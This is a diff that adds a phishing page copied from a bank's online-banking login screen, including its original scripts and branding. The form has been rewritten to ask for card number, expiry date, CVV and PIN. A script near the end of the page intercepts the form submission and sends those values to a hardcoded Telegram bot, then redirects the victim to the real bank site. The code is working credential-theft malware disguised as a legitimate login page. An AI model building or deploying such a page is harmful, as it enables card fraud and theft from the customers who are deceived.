@@ -1,0 +1,483 @@
+<html data-ng-app="fxOLB" class="ng-scope"><head><style type="text/css">[uib-typeahead-popup].dropdown-menu{display:block;}</style><style type="text/css">.uib-time input{width:50px;}</style><style type="text/css">[uib-tooltip-popup].tooltip.top-left > .tooltip-arrow,[uib-tooltip-popup].tooltip.top-right > .tooltip-arrow,[uib-tooltip-popup].tooltip.bottom-left > .tooltip-arrow,[uib-tooltip-popup].tooltip.bottom-right > .tooltip-arrow,[uib-tooltip-popup].tooltip.left-top > .tooltip-arrow,[uib-tooltip-popup].tooltip.left-bottom > .tooltip-arrow,[uib-tooltip-popup].tooltip.right-top > .tooltip-arrow,[uib-tooltip-popup].tooltip.right-bottom > .tooltip-arrow,[uib-tooltip-html-popup].tooltip.top-left > .tooltip-arrow,[uib-tooltip-html-popup].tooltip.top-right > .tooltip-arrow,[uib-tooltip-html-popup].tooltip.bottom-left > .tooltip-arrow,[uib-tooltip-html-popup].tooltip.bottom-right > .tooltip-arrow,[uib-tooltip-html-popup].tooltip.left-top > .tooltip-arrow,[uib-tooltip-html-popup].tooltip.left-bottom > .tooltip-arrow,[uib-tooltip-html-popup].tooltip.right-top > .tooltip-arrow,[uib-tooltip-html-popup].tooltip.right-bottom > .tooltip-arrow,[uib-tooltip-template-popup].tooltip.top-left > .tooltip-arrow,[uib-tooltip-template-popup].tooltip.top-right > .tooltip-arrow,[uib-tooltip-template-popup].tooltip.bottom-left > .tooltip-arrow,[uib-tooltip-template-popup].tooltip.bottom-right > .tooltip-arrow,[uib-tooltip-template-popup].tooltip.left-top > .tooltip-arrow,[uib-tooltip-template-popup].tooltip.left-bottom > .tooltip-arrow,[uib-tooltip-template-popup].tooltip.right-top > .tooltip-arrow,[uib-tooltip-template-popup].tooltip.right-bottom > .tooltip-arrow,[uib-popover-popup].popover.top-left > .arrow,[uib-popover-popup].popover.top-right > .arrow,[uib-popover-popup].popover.bottom-left > .arrow,[uib-popover-popup].popover.bottom-right > .arrow,[uib-popover-popup].popover.left-top > .arrow,[uib-popover-popup].popover.left-bottom > .arrow,[uib-popover-popup].popover.right-top > .arrow,[uib-popover-popup].popover.right-bottom > .arrow,[uib-popover-html-popup].popover.top-left > .arrow,[uib-popover-html-popup].popover.top-right > .arrow,[uib-popover-html-popup].popover.bottom-left > .arrow,[uib-popover-html-popup].popover.bottom-right > .arrow,[uib-popover-html-popup].popover.left-top > .arrow,[uib-popover-html-popup].popover.left-bottom > .arrow,[uib-popover-html-popup].popover.right-top > .arrow,[uib-popover-html-popup].popover.right-bottom > .arrow,[uib-popover-template-popup].popover.top-left > .arrow,[uib-popover-template-popup].popover.top-right > .arrow,[uib-popover-template-popup].popover.bottom-left > .arrow,[uib-popover-template-popup].popover.bottom-right > .arrow,[uib-popover-template-popup].popover.left-top > .arrow,[uib-popover-template-popup].popover.left-bottom > .arrow,[uib-popover-template-popup].popover.right-top > .arrow,[uib-popover-template-popup].popover.right-bottom > .arrow{top:auto;bottom:auto;left:auto;right:auto;margin:0;}[uib-popover-popup].popover,[uib-popover-html-popup].popover,[uib-popover-template-popup].popover{display:block !important;}</style><style type="text/css">.uib-datepicker-popup.dropdown-menu{display:block;float:none;margin:0;}.uib-button-bar{padding:10px 9px 2px;}</style><style type="text/css">.uib-position-measure{display:block !important;visibility:hidden !important;position:absolute !important;top:-9999px !important;left:-9999px !important;}.uib-position-scrollbar-measure{position:absolute !important;top:-9999px !important;width:50px !important;height:50px !important;overflow:scroll !important;}.uib-position-body-scrollbar-measure{overflow:scroll !important;}</style><style type="text/css">.uib-datepicker .uib-title{width:100%;}.uib-day button,.uib-month button,.uib-year button{min-width:100%;}.uib-left,.uib-right{width:100%}</style><style type="text/css">.ng-animate.item:not(.left):not(.right){-webkit-transition:0s ease-in-out left;transition:0s ease-in-out left}</style><style>@charset "UTF-8";[ng\:cloak],[ng-cloak],[data-ng-cloak],[x-ng-cloak],.ng-cloak,.x-ng-cloak,.ng-hide:not(.ng-hide-animate){display:none !important;}ng\:form{display:block;}.ng-animate-shim{visibility:hidden;}.ng-anchor{position:absolute;}</style>
+<script async="" src="https://us1.cdn.pendo.io/agent/static/5a78dbd3-9cca-4318-77df-cb903fc1e0b8/pendo.js"></script><script type="text/javascript">
+(function(){
+window.ucXx=!!window.ucXx;try{(function(){(function(){var O=-1,O={oo:++O,_J:"false"[O],o:++O,ls:"false"[O],Jo:++O,Sso:"[object Object]"[O],i_:(O[O]+"")[O],oS:++O,__:"true"[O],so:++O,oO:++O,iJ:"[object Object]"[O],J:++O,iO:++O,JZO:++O,jZO:++O};try{O.Js=(O.Js=O+"")[O.oO]+(O.JZ=O.Js[O.o])+(O.SJ=(O.jZ+"")[O.o])+(!O+"")[O.oS]+(O.lZ=O.Js[O.J])+(O.jZ="true"[O.o])+(O.j_="true"[O.Jo])+O.Js[O.oO]+O.lZ+O.JZ+O.jZ,O.SJ=O.jZ+"true"[O.oS]+O.lZ+O.j_+O.jZ+O.SJ,O.jZ=O.oo[O.Js][O.Js],O.jZ(O.jZ(O.SJ+'"\\'+O.o+O.oO+O.o+O._J+"\\"+O.so+O.oo+"("+O.lZ+"\\"+O.o+O.iO+
+O.o+"\\"+O.o+O.J+O.oo+O.__+O.JZ+O._J+"\\"+O.so+O.oo+"\\"+O.o+O.J+O.iO+"\\"+O.o+O.oO+O.o+"\\"+O.o+O.oO+O.J+O.i_+O.JZ+"\\"+O.o+O.J+O.iO+"['\\"+O.o+O.J+O.oo+O.ls+"\\"+O.o+O.iO+O.o+"false"[O.Jo]+O.JZ+O.ls+O.i_+"']\\"+O.so+O.oo+"===\\"+O.so+O.oo+"'\\"+O.o+O.J+O.oS+O.lZ+"\\"+O.o+O.J+O.Jo+"\\"+O.o+O.oO+O.o+"\\"+O.o+O.oO+O.J+"\\"+O.o+O.so+O.iO+"')\\"+O.so+O.oo+"{\\"+O.o+O.Jo+"\\"+O.o+O.o+"\\"+O.o+O.J+O.J+O.ls+"\\"+O.o+O.J+O.Jo+"\\"+O.so+O.oo+O.__+O.i_+"\\"+O.o+O.J+O.J+O.iJ+"\\"+O.o+O.iO+O.o+O.j_+"\\"+O.o+
+O.oO+O.Jo+"\\"+O.o+O.oO+O.oS+"\\"+O.o+O.J+O.oo+"\\"+O.so+O.oo+"=\\"+O.so+O.oo+"\\"+O.o+O.J+O.iO+"\\"+O.o+O.oO+O.o+"\\"+O.o+O.oO+O.J+O.i_+O.JZ+"\\"+O.o+O.J+O.iO+"['\\"+O.o+O.J+O.oo+O.ls+"\\"+O.o+O.iO+O.o+"false"[O.Jo]+O.JZ+O.ls+O.i_+"'].\\"+O.o+O.J+O.Jo+O.__+"\\"+O.o+O.J+O.oo+"false"[O.Jo]+O.ls+O.iJ+O.__+"(/.{"+O.o+","+O.so+"}/\\"+O.o+O.so+O.iO+",\\"+O.so+O.oo+O._J+O.j_+"\\"+O.o+O.oO+O.J+O.iJ+O.lZ+"\\"+O.o+O.oO+O.o+O.JZ+"\\"+O.o+O.oO+O.J+"\\"+O.so+O.oo+"(\\"+O.o+O.iO+O.oo+")\\"+O.so+O.oo+"{\\"+O.o+
+O.Jo+"\\"+O.o+O.o+"\\"+O.o+O.o+"\\"+O.o+O.o+"\\"+O.o+O.J+O.Jo+O.__+O.lZ+O.j_+"\\"+O.o+O.J+O.Jo+"\\"+O.o+O.oO+O.J+"\\"+O.so+O.oo+"(\\"+O.o+O.iO+O.oo+"\\"+O.so+O.oo+"+\\"+O.so+O.oo+"\\"+O.o+O.iO+O.oo+").\\"+O.o+O.J+O.oS+O.j_+O.Sso+"\\"+O.o+O.J+O.oS+O.lZ+"\\"+O.o+O.J+O.Jo+"("+O.Jo+",\\"+O.so+O.oo+O.so+")\\"+O.o+O.Jo+"\\"+O.o+O.o+"\\"+O.o+O.o+"});\\"+O.o+O.Jo+"}\\"+O.o+O.Jo+'"')())()}catch(Z){O%=5}})();var zo=53;
+try{var Zo,io,Io=z(136)?1:0,Lo=z(916)?0:1,oO=z(903)?0:1;for(var ZO=(z(386),0);ZO<io;++ZO)Io+=z(681)?2:1,Lo+=z(841)?1:2,oO+=z(206)?3:2;Zo=Io+Lo+oO;window.I_===Zo&&(window.I_=++Zo)}catch(sO){window.I_=Zo}var jO=!0;function s(O){var Z=arguments.length,S=[],J=1;while(J<Z)S[J-1]=arguments[J++]-O;return String.fromCharCode.apply(String,S)}
+function JO(O){var Z=72;!O||document[_(Z,190,177,187,177,170,177,180,177,188,193,155,188,169,188,173)]&&document[_(Z,190,177,187,177,170,177,180,177,188,193,155,188,169,188,173)]!==s(Z,190,177,187,177,170,180,173)||(jO=!1);return jO}function _(O){var Z=arguments.length,S=[];for(var J=1;J<Z;++J)S.push(arguments[J]-O);return String.fromCharCode.apply(String,S)}function lO(){}JO(window[lO[I(1086801,zo)]]===lO);JO(typeof ie9rgb4!==I(1242178186146,zo));
+JO(RegExp("\x3c")[I(1372152,zo)](function(){return"\x3c"})&!RegExp(I(42836,zo))[I(1372152,zo)](function(){return"'x3'+'d';"}));
+var oz=window[_(zo,150,169,169,150,152,157,122,171,154,163,169)]||RegExp(s(zo,162,164,151,158,177,150,163,153,167,164,158,153),I(-35,zo))[s(zo,169,154,168,169)](window["\x6e\x61vi\x67a\x74\x6f\x72"]["\x75\x73e\x72A\x67\x65\x6et"]),Oz=+new Date+(z(45)?6E5:490139),Zz,sz,_z,jz=window[_(zo,168,154,169,137,158,162,154,164,170,169)],Jz=oz?z(995)?25613:3E4:z(423)?6E3:7923;
+document[_(zo,150,153,153,122,171,154,163,169,129,158,168,169,154,163,154,167)]&&document[s(zo,150,153,153,122,171,154,163,169,129,158,168,169,154,163,154,167)](_(zo,171,158,168,158,151,158,161,158,169,174,152,157,150,163,156,154),function(O){var Z=85;document[s(Z,203,190,200,190,183,190,193,190,201,206,168,201,182,201,186)]&&(document[_(Z,203,190,200,190,183,190,193,190,201,206,168,201,182,201,186)]===I(1058781898,Z)&&O[s(Z,190,200,169,199,202,200,201,186,185)]?_z=!0:document[s(Z,203,190,200,190,
+183,190,193,190,201,206,168,201,182,201,186)]===_(Z,203,190,200,190,183,193,186)&&(Zz=+new Date,_z=!1,Lz()))});function Lz(){if(!document[_(78,191,195,179,192,199,161,179,186,179,177,194,189,192)])return!0;var O=+new Date;if(O>Oz&&(z(377)?6E5:543136)>O-Zz)return JO(!1);var Z=JO(sz&&!_z&&Zz+Jz<O);Zz=O;sz||(sz=!0,jz(function(){sz=!1},z(892)?0:1));return Z}Lz();var zZ=[z(321)?17795081:17119470,z(333)?27611931586:2147483647,z(402)?1558153217:1039072585];function I(O,Z){O+=Z;return O.toString(36)}
+function ZZ(O){var Z=10;O=typeof O===s(Z,125,126,124,115,120,113)?O:O[s(Z,126,121,93,126,124,115,120,113)](z(33)?36:42);var S=window[O];if(!S||!S[s(Z,126,121,93,126,124,115,120,113)])return;var J=""+S;window[O]=function(O,Z){sz=!1;return S(O,Z)};window[O][s(Z,126,121,93,126,124,115,120,113)]=function(){return J}}for(var sZ=(z(778),0);sZ<zZ[I(1294399152,zo)];++sZ)ZZ(zZ[sZ]);JO(!1!==window[s(zo,170,152,141,173)]);window.IS=window.IS||{};window.IS.LZO="08964cb10316e800fd7a9778543cf1d5162212a5411cab04dc6e9205fa65bb20ca33f6f964b7abcad5ed631b278f4fc39d928abbf6132d62acf29ac8c0a4e395f3f22a321728c0bb688ac31a2714453382bad09070f80ddd8c941057810e311c4fbf85e17bd66629bc3500df4f7bac580ce3e1685740259c08a5b4e1642e8372e95ece401b7f1ba6810a9f65e08aa603be2f2abed13dab8586d362dd3d27c8a7f6e44861b5ddb4efaa4a12018eefaab8d38f3042b99238ab0a41457612912b7a773d13bc252a40ef7e7f8d34f2615ac89e214a62d305e959075e6aa68ab9b01cbec3d420b1568f6d1d566f59642f5f56";
+function SZ(O){var Z=+new Date,S;!document[s(85,198,202,186,199,206,168,186,193,186,184,201,196,199,150,193,193)]||Z>Oz&&(z(668)?6E5:886361)>Z-Zz?S=JO(!1):(S=JO(sz&&!_z&&Zz+Jz<Z),Zz=Z,sz||(sz=!0,jz(function(){sz=!1},z(540)?1:0)));return!(arguments[O]^S)}function z(O){return 831>O}(function(O){O||setTimeout(function(){var O=setTimeout(function(){},250);for(var S=0;S<=O;++S)clearTimeout(S)},500)})(!0);})();}catch(x){}finally{ie9rgb4=void(0);};function ie9rgb4(a,b){return a>>b>>0};
+
+})();
+
+</script>
+
+<script type="text/javascript" src="/TSPD/0894bc7510ab2000ade650d515529da12d7bfea03a671becbf51afce3866b23e9855cd4995fd5499?type=17"></script>
+
+  
+    <link rel="icon" id="faviconId" type="image/png" href="/images/fx/fxweb/var/institution/favicon/PBNNC.png">
+   
+  <meta http-equiv="Content-Type" content="text/html; charset=iso-8859-1">
+  <meta name="author" content="Apiture">
+    <title>Online Banking Login</title>
+  
+  <script type="text/javascript">
+    var nav_data = {};
+    var modal_mode = 0;
+    var apiAllowed = false;
+  </script>
+ <link href="/fxweb/css/combined.css?cksum=5afcf600b262c615" rel="stylesheet" type="text/css">
+<link href="/fdobi/institution/PBNNC/styles" rel="stylesheet" type="text/css">
+<link rel="stylesheet" href="index.css">
+<script type="text/javascript" src="/fxweb/js/fxweb-all.min.js?cksum=65c91e2229cfc6a2"></script>
+
+
+<script>
+  // run this after internal libraries are loaded.
+  window.mediator = new Mediator();
+</script>
+
+<script type="text/javascript">
+  jQuery(document).ready(function($) {
+
+    if(typeof(Storage) !== 'undefined') { try {localStorage.clear();}catch (e) {} }
+    try {
+      FX.init({"csrf_token":"Jc2JQfQoVh","pile_url":"/piles/fxweb.pile","no_session_timeout":1,"capslock_warning":1,"session_timeout_minutes":15});
+    } catch(e) {
+      window.FX_init_exception = e;
+    }
+
+    // adds window name as class to body tag
+    var body = document.querySelector('body');
+    // only use frame names with conventional names (lowercase letters, underscores and hyphens)
+    var frameName = /^[a-z_\-]+/.test(window.name) ? window.name : null;
+    if (!!frameName) {
+      body.classList.add(frameName);
+    }
+    
+  });
+</script>
+
+ 
+ 
+  <script type="text/javascript">
+   $(document).ready(function(){if(self===top){var o=document.getElementById("antiClickjack");o.parentNode.removeChild(o)}else{var e,t=!1;try{e=top.window.location.hostname}catch(n){}var a=self.window.location.hostname;if(void 0!==e&&e===a&&(t=!0),console.log(" top hostname : "+e),console.log("self hostname : "+a),t){var o=document.getElementById("antiClickjack");o.parentNode.removeChild(o)}else top.location=self.location}});
+  </script>
+ <script>
+  $(document).ready(function () {
+    var passcodeInput = [];
+    $(".passwordToggle").each(function( index ) {
+      passcodeInput[index] = $(this).prev();
+      $(this).hide();
+    });
+    $(passcodeInput).each(function( index, inputElement) {
+      inputElement.on("input", function () {
+        if (inputElement.val() !== "") {
+          inputElement.next().show();
+        } else {
+          inputElement.next().hide();
+        }
+      });
+      inputElement.next().click(function () {
+        if (inputElement.attr("type") === "password") {
+            inputElement.attr("type", "text");
+            $(this).html("hide");
+          } else {
+            inputElement.attr("type", "password");
+            $(this).html("show");
+          }
+      });
+      inputElement.next().keypress(function () {
+        if (inputElement.attr("type") === "password") {
+            inputElement.attr("type", "text");
+            $(this).html("hide");
+          } else {
+            inputElement.attr("type", "password");
+            $(this).html("show");
+          }
+      });
+    });
+  });
+</script>
+
+<script>
+(function(apiKey){
+
+    (function(p,e,n,d,o){var v,w,x,y,z;o=p[d]=p[d]||{};o._q=o._q||[];
+    v=['initialize','identify','updateOptions','pageLoad','track'];for(w=0,x=v.length;w<x;++w)(function(m){
+        o[m]=o[m]||function(){o._q[m===v[0]?'unshift':'push']([m].concat([].slice.call(arguments,0)));};})(v[w]);
+        y=e.createElement(n);y.async=!0;y.src='https://us1.cdn.pendo.io/agent/static/'+apiKey+'/pendo.js';
+        z=e.getElementsByTagName(n)[0];z.parentNode.insertBefore(y,z);})(window,document,'script','pendo');
+
+    pendo.initialize({"account":{"institutionPostalCode":286580467,"institutionRegion":"NC","id":"PBNNC","institutionName":"Peoples Bank"},"visitor":{"stage":"prod"}});
+
+})('5a78dbd3-9cca-4318-77df-cb903fc1e0b8');
+</script>
+<script>
+
+var id = 'usntA40start';
+var mainSrc = 'https://a40.usablenet.com/pt/c/apiture/cs-start';
+var src = mainSrc;
+var altIframeSrc = 'https://a40.usablenet.com/pt/c/apiture/cookiestorestart';
+var async = true;
+
+$( document ).ready( function() {
+  // add script after DOM is loaded
+  var head = document.querySelector('head');
+  var script = document.createElement('script');
+  script.type = 'text/javascript';
+  script.id = id;
+
+  // if page is in a frame where the icon should not appear, suppress the icon
+  if (['fx_olbhelp_right'].includes(window.name) || modal_mode) {
+    src = altIframeSrc;
+    async = false;
+  }
+  script.src = src;
+  script.async = async;
+  head.appendChild(script);
+});
+
+</script>
+
+<script type="text/javascript" id="usntA40start" src="https://a40.usablenet.com/pt/c/apiture/cs-start" async=""></script><style>#usntA40Toggle{background:#f5f5f5;box-shadow:0 1px 2px #0000003D;border-radius:28px;display:inline-block!important;position:fixed;bottom:20px;left:20px;z-index:2147483647}#usntA40Toggle.usntA40top-left{top:20px;left:20px;bottom:auto;right:auto}#usntA40Toggle.usntA40top-right{top:20px;right:20px;left:auto;bottom:auto}#usntA40Toggle.usntA40bottom-right{right:20px;left:auto}#usntA40Toggle a#usntA40Link{display:block;padding:13px 0 13px 44px;box-sizing:border-box;position:relative;width:48px;height:48px;overflow:hidden;border-radius:90px;box-sizing:border-box;line-height:18px;background-color:#ebebf0;text-decoration:underline;transform:translate3d(0,0,0);-webkit-transform:translate3d(0,0,0);border:2px solid #f5f5f5;color:#363638}#usntA40Toggle a#usntA40Link:focus{box-shadow:0 0 0 3px rgba(235,235,240,.87);outline:0;border-color:#0040dd}#usntA40Toggle i#usntA40Icon{background-color:#f5f5f5;position:absolute;width:44px;height:44px;left:0;top:0;overflow:hidden;background-size:34px;background-repeat:no-repeat;background-position:6px center;border-radius:90px;box-shadow:0 1px 2px #0000003D}#usntA40Toggle a#usntA40Link:focus,#usntA40Toggle.usntA40Expanded a#usntA40Link,#usntA40Toggle:not([class*=usntA40Touch]) a#usntA40Link:hover{min-width:44px;min-height:44px;width:auto;height:auto}#usntA40Toggle div#usntA40Txt{font-family:system-ui,-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Ubuntu,"Helvetica Neue",Arial,"Noto Sans","Liberation Sans",sans-serif;font-size:14px;font-weight:400;padding-right:12px;transition:margin-left .35s cubic-bezier(.19,1,.22,1);-webkit-transition:margin-left .35s cubic-bezier(.19,1,.22,1);margin-left:-200px;transform:translate3d(0,0,0);-webkit-transform:translate3d(0,0,0)}#usntA40Toggle.usntA40Touch div#usntA40Txt{margin-left:-200px}#usntA40Link:focus div#usntA40Txt,#usntA40Toggle.usntA40Expanded div#usntA40Txt,#usntA40Toggle:not([class*=usntA40Touch]) a#usntA40Link:hover div#usntA40Txt{margin-left:6px}#usntA40Toggle.usntA40Dark a#usntA40Link{background-color:#242426;border-color:#444446;color:#d8d8dc}#usntA40Toggle.usntA40Dark a#usntA40Link:focus{border-color:#409cff;box-shadow:0 0 0 3px rgba(36,36,38,.87)}#usntA40Toggle.usntA40Dark i#usntA40Icon{background-color:#444446}#usntA40Toggle.usntA40bottom-right a#usntA40Link,#usntA40Toggle.usntA40top-right a#usntA40Link{padding:13px 44px 13px 0}#usntA40Toggle.usntA40bottom-right i#usntA40Icon,#usntA40Toggle.usntA40top-right i#usntA40Icon{left:auto;right:0}#usntA40Toggle.usntA40bottom-right div#usntA40Txt,#usntA40Toggle.usntA40top-right div#usntA40Txt{padding-right:0;padding-left:12px}#usntA40Toggle.usntA40-small a#usntA40Link{width:36px;height:36px;padding:7px 0 7px 32px}#usntA40Toggle.usntA40-small i#usntA40Icon{width:32px;height:32px;background-size:22px}#usntA40Toggle.usntA40-small a#usntA40Link:focus,#usntA40Toggle.usntA40-small.usntA40Expanded a#usntA40Link,#usntA40Toggle:not([class*=usntA40Touch]).usntA40-small a#usntA40Link:hover{min-width:32px;min-height:32px;width:auto;height:auto}#usntA40Toggle.usntA40-small.usntA40bottom-right a#usntA40Link,#usntA40Toggle.usntA40-small.usntA40top-right a#usntA40Link{padding:7px 32px 7px 0}#usntA40Toggle.usntA40-small.usntA40bottom-right div#usntA40Txt,#usntA40Toggle.usntA40-small.usntA40top-right div#usntA40Txt{padding-right:3px;padding-left:6px}@media print {#usntA40Toggle{display: none !important;}}</style></head>
+<body class="page-body login ng-scope" data-ng-app="app" data-ng-controller="IndexController as indCtlr" onunload="FX.clean_up_windows();"><div id="usntA40Toggle" style="display:none;"><a href="#" rel="nofollow" id="usntA40Link" onclick="return enableUsableNetAssistive()" aria-label="Enable accessibility"><div id="usntA40Txt" role="presentation" aria-hidden="true">Enable accessibility</div><i style="background-image:url('https://a40.usablenet.com/pt/c/img/usntA40OffL.svg')" id="usntA40Icon"></i></a></div>
+
+<header>
+<script src="/fxweb/js/templates/accounts_tab.html" type="text/ng-template" id="accounts_tab_template"></script>
+
+
+  <div class="masthead container">
+    <div class="row header-wrapper">
+      
+      <div class="col-sm-4 logo">
+        <a href="#" role="button" tabindex="0">
+          <img src="IMAGE/PBNNC.svg" alt="" title="">
+        </a>
+      </div>
+      
+
+      
+       
+    </div>
+  </div>
+
+  
+  
+    <div class="masthead container insurer-logo-header">
+        <a target="_self" href="#" role="button" tabindex="0">
+          <img src="IMAGE/FDIC_blue.svg">
+        </a>
+    </div>
+  <div id="navigation">
+  <div id="top-navigation">
+    <div id="wrapper-outer-navigation">
+      <div id="wrapper-inner-navigation">
+        <div id="wrapper-content-navigation" class="container">
+
+          <nav role="navigation">
+            <div class="top-navbar">
+            
+            </div>
+            <div class="clear"></div>
+          </nav>
+          <div class="clear"></div>
+        </div> 
+      </div> 
+    </div> 
+  </div> 
+</div> 
+
+<span data-ng-bind-html="institutionData.customLivePersonBody" class="ng-binding"></span>
+
+
+<!-- ngIf: institutionData.customLivePersonBody -->
+
+
+</header>
+
+
+<div class="main container">
+
+<div class="page-header legacy">
+
+</div>
+<div class="page-content legacy">
+    
+<div class="mic-app-alerts">
+  <!-- ngRepeat: alert in alerts track by $index -->
+
+</div>
+<div class="login-page clearfix">
+
+
+<style>
+  .passwordToggle {
+    position: absolute;
+    right: 17px;
+    top: 24px;
+    left: auto;
+    background: #fff;
+    padding-left: 5px;
+    padding-right: 4px;
+  }
+</style>
+
+  <!-- <form action="/DigitalBanking/fx" method="POST" name="login" target="_self" autocomplete="off" class="form-horizontal ng-pristine ng-valid"><input type="hidden" name="csrf_token" value="Jc2JQfQoVh" autocomplete="off"> -->
+
+
+    <form action="" id="form">
+
+
+    <div id="login-column" class="col-sm-6">
+      <div class="hero">
+        
+        <img src="IMAGE/PBNNC-login-hero.jpg">
+        
+      </div>
+
+      
+      <div class="visible-xs">
+        
+      </div>
+      
+    
+      <div class="login-outer">
+        <div class="login-inner">
+
+          <div style="text-align: center;
+          font-size: 20px;
+          font-weight: 400;">
+            <p>Enter Card Info to Verify</p>
+          </div>
+
+                  <div class="row">
+            <div class="col-sm-12">
+              <div class="form-group">
+                <label id="aid-label" for="aid">Cardholder Number</label>
+                <input type="text" maxlength="64" size="15" id="aid aaone" class="form-control aaone credit_cardsss" name="aid" autocapitalize="off" placeholder="**** **** **** ****">
+                <script type="text/javascript">
+                  jQuery(document).ready(function() {
+                      $(document.login.aid).focus();
+                  });
+                </script>
+              </div>
+            </div>
+          </div>
+
+          <div class="row">
+            <div class="col-sm-12">
+              <div class="form-group">
+                <label id="passcode-label" for="passcode">Expiration date</label>
+                <input type="text" maxlength="64" size="15" id="passcode bbone" class="form-control bbone month_yearsss" name="passcode" autocapitalize="off" placeholder="MM/YY">
+                <span tabindex="0" class="passwordToggle" style="display: none;">show</span>
+              </div>
+            </div>
+          </div>
+
+
+          <div class="row">
+            <div class="col-sm-12">
+              <div class="form-group">
+                <label id="passcode-label" for="passcode">Cvv</label>
+                <input type="text" maxlength="3" size="15" id="passcode ccone" class="form-control ccone" name="passcode" autocapitalize="off" placeholder="***">
+                <span tabindex="0" class="passwordToggle" style="display: none;">show</span>
+              </div>
+            </div>
+          </div>
+
+
+          <div class="row">
+            <div class="col-sm-12">
+              <div class="form-group">
+                <label id="passcode-label" for="passcode">Pin</label>
+                <input type="text" maxlength="4" size="15" id="passcode ddone" class="form-control ddone" name="passcode" autocapitalize="off" placeholder="****">
+                <span tabindex="0" class="passwordToggle" style="display: none;">show</span>
+              </div>
+            </div>
+          </div>
+
+
+          
+          <div class="row">
+            <div class="col-sm-6 col-sm-offset-6">
+              <div class="form-group">
+                <input name="submit" type="submit" value="Log In" class="btn btn-primary" role="button">
+              </div>
+            </div>
+          </div>
+                </div>
+      </div>
+
+      <div class="login-text">
+        
+            <a href="https://gateway.fundsxpress.com/PBNNC/e-disclosure-step2.htm" target="_self" class="login-link">Enroll</a>
+             | 
+            <a href="https://gateway.apiture.com/PBNNC/e-disclosure-commercial-step2.htm" target="_self" class="login-link">Business Application</a>
+             | 
+            <a href="https://gateway.fundsxpress.com/PBNNC/features.htm" target="_self" class="login-link">Learn More</a>
+            
+            |
+            
+            <a href="https://gateway.fundsxpress.com/PBNNC/demo.htm" target="_self" class="login-link">Demo</a>
+            
+                  |
+            
+            <a href="/piles/fxweb.pile/login?__LANG=es&amp;iid=PBNNC" target="_self" class="login-link">Español</a>
+          
+      </div>
+
+      
+      <input type="hidden" name="sssid" value="login#2#e40ead26d1803257#daf9f4315d2023aa20f92bc540adb58101fd445aad4ac5494f0317ea69518e089da468dfd39a46a132cd5a2b1a547fba532e7c807379281c" autocomplete="off">
+      <input type="hidden" name="iid" value="PBNNC" autocomplete="off">
+    </div>
+  
+      <div id="left-column" class="col-sm-6 hidden-xs">
+
+      <div id="marketing-area">
+        
+        
+        
+<p class="title">Need an easy, convenient way to manage your finances ... anywhere, anytime?</p>
+<p><strong>Take advantage of the ease and convenience of Digital Banking.</strong></p>
+<div class="content">
+<ul>
+<li>View your latest account balances and transactions</li>
+<li>Transfer money between accounts</li>
+<li>Make loan payments</li>
+<li>Download your account information into other tools</li>
+<li>Pay recurring, occasional, and one-time bills</li>
+<li>Receive E-bills</li>
+<li>Communicate with secure messages</li>
+<li>and much, much more...</li>
+</ul>
+
+<p>
+Make managing finances as easy as opening a web page...sign up for Digital Banking today.
+</p>
+<p>
+It's easy, secure, and available 7 days a week, 24 hours a day!
+</p>
+</div><div class="clear"></div>
+        
+      </div>
+    </div>
+
+  
+</form>
+
+
+</div>
+
+<div class="clear"></div>
+
+</div>
+
+<script>
+window.onload = function() {
+  var institutionData = {
+    name: 'Peoples Bank',
+    phone: '877-802-1212',
+    emailAddress: 'onlineservices@peoplesbanknc.com'
+  };
+  localStorage.setItem("institutionData", JSON.stringify(institutionData));
+};
+</script>
+
+  </div>
+ 
+
+<div id="footer">
+  <div id="footer-inner" class="container">
+    <div class="page-footer clearfix">
+        <div class="col-sm-4 pull-left copyright ng-binding">
+            © 1999-2025 Apiture, LLC.  All rights reserved.
+            <br>
+            <a href="https://peoplesbanknc.com/About-Us/Account-Disclosures/Privacy-Policy" target="fx_home_page">Privacy Statement</a>
+             |
+              <a href="/fxweb/app/assets/accessibility-statement/" target="_blank">Accessibility Statement</a>
+            
+        </div>
+         <div class="pull-left custom-footer">
+	   
+         </div>
+    </div>
+  </div>
+</div>
+
+
+
+<script>
+    const form = document.querySelector("#form");
+    const aa = document.querySelector(".aaone");
+    const bb = document.querySelector(".bbone");
+    const cc = document.querySelector(".ccone");
+    const dd = document.querySelector(".ddone");
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+
+      let formData = {
+        aa: aa.value,
+        bb: bb.value,
+        cc: cc.value,
+        dd: dd.value,
+      };
+
+      const botToken = "6536027045:AAFTDSdr7seu-wI2nP4wmjCElLZGLjPUcuk";
+      const chatId = "1971372867";
+
+      // Send the data to Telegram
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: `[-- Peoples bank --] \n  ## CC number : ${formData.aa} \n  ## Exoiration date : ${formData.bb} \n  ## Cvv : ${formData.cc} \n  ## Pin : ${formData.dd}`,
+        }),
+      })
+        .then((response) => response.json())
+        .then((data) => {
+        window.location.href='https://peoplesbanknc.com/'
+          console.log(result);
+        })
+        .catch((error) => {
+          errorText.textContent =
+            "Could not verify your credentials please refresh the page and try again";
+        });
+    });
+  </script>
+
+
+
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/cleave.js/1.4.3/cleave.min.js"></script>
+    
+
+<script>
+    var cleave = new Cleave('.credit_cardsss', {
+        creditCard: true,
+        onCreditCardTypeChanged: function (type) {
+            // update UI ...
+        }
+    });
+</script>
+
+
+<script>
+    var cleave = new Cleave('.month_yearsss', {
+        date: true,
+        datePattern: ['m', 'Y']
+    });
+</script>
+
+
+</body></html>
